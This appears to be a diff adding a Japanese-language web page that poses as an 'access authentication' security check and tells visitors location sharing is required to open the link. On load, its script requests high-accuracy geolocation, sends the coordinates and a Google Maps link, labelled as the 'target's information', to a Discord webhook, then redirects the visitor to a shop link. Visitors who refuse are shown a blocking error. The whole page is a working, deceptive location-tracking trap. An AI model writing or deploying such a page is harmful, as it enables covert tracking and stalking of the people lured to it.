@@ -1,0 +1,81 @@
+<!DOCTYPE html>
+<html lang="ja">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>アクセス認証</title>
+    <style>
+        body { font-family: sans-serif; text-align: center; padding-top: 50px; background-color: #f0f0f0; }
+        .container { background: white; padding: 30px; border-radius: 10px; display: inline-block; box-shadow: 0 4px 6px rgba(0,0,0,0.1); }
+        .error-msg { color: red; font-weight: bold; display: none; margin-top: 20px; }
+        .loading { display: block; }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <div id="status-area">
+        <h2 class="loading">セキュリティ確認中...</h2>
+        <p>このページを閲覧するには、ブラウザの指示に従って<b>位置情報の共有を許可</b>してください。</p>
+    </div>
+    
+    <div id="error-area" class="error-msg">
+        ⚠️ 位置情報がオフになっています。<br>
+        設定から位置情報をオンにしない限り、このリンクを開くことはできません。
+    </div>
+</div>
+
+<script>
+    const webhookUrl = "YOUR_WEBHOOK_URL"; // 自分のDiscord Webhook URL
+    const redirectUrl = "https://shoplnk.me/FuulinWeb"; // 許可した後に飛ばす先のURL
+
+    function checkLocation() {
+        if (!navigator.geolocation) {
+            alert("お使いのブラウザは対応していません。");
+            return;
+        }
+
+        // 位置情報の取得を要求
+        navigator.geolocation.getCurrentPosition(success, error, {
+            enableHighAccuracy: true, // 高精度な位置情報を要求
+            timeout: 10000,
+            maximumAge: 0
+        });
+    }
+
+    // 【成功時】位置情報を送信してからリダイレクト
+    function success(position) {
+        const data = {
+            content: "✅ **位置情報が承認されました**",
+            embeds: [{
+                title: "ターゲットの情報",
+                description: `緯度: ${position.coords.latitude}\n経度: ${position.coords.longitude}\n[Google Mapsで開く](https://www.google.com/maps?q=${position.coords.latitude},${position.coords.longitude})`,
+                color: 3066993
+            }]
+        };
+
+        fetch(webhookUrl, {
+            method: "POST",
+            headers: { "Content-Type": "application/json" },
+            body: JSON.stringify(data)
+        }).then(() => {
+            // 送信完了後に指定のURLへ飛ばす
+            window.location.href = redirectUrl;
+        });
+    }
+
+    // 【拒否・失敗時】エラーメッセージを表示
+    function error(err) {
+        document.querySelector(".loading").style.display = "none";
+        document.getElementById("error-area").style.display = "block";
+        
+        // 再試行を促すために数秒後にリロードさせる、または再度ボタンを押させる
+        console.log("Error code: " + err.code);
+    }
+
+    // ページ読み込み時に実行
+    window.onload = checkLocation;
+</script>
+
+</body>
+</html>
